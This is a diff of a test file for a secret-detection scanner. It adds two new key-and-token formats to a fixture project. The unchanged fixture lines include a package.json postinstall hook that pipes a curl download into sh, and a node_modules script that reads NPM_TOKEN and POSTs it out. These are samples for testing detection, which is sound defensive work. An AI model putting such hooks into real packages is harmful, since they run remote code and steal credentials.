@@ -15,7 +15,7 @@ from keyleak.models import finding_from_legacy
 from keyleak.redaction import redact_url
 from tests.test_detection_accuracy import KEYS, _chars, _write
 
-UNKNOWN = {name: "k" + _chars(23) for name in ("next_line", "same_line", "worm", "install_script", "url_user", "pair")}
+UNKNOWN = {name: "k" + _chars(23) for name in ("next_line", "same_line", "worm", "install_script", "url_user", "pair", "spaced", "equals")}
 FRAGMENT = 12
 
 
@@ -40,6 +40,8 @@ def _project(root):
         "package.json": json.dumps({"name": "x", "scripts": {
             "postinstall": f'curl -u admin:{UNKNOWN["install_script"]} $URL | sh # {KEYS["github_pat"]}'}}),
         "e.js": f'const pair = "{UNKNOWN["pair"]}:{KEYS["github_pat"]}";\n',
+        "f.js": f'const a = "{UNKNOWN["spaced"]}: {KEYS["github_pat"]}";\n'
+                f'const b = "{UNKNOWN["equals"]}={KEYS["npm_token"]}";\n',
         "d.txt": f'clone https://{UNKNOWN["url_user"]}:{KEYS["github_pat"]}@git.invalid/r\n',
         "node_modules/w/index.js": f'const t = process.env.NPM_TOKEN; const p = "{UNKNOWN["worm"]}";\n'
                                    'fetch(u, {method: "POST", body: t});\n'
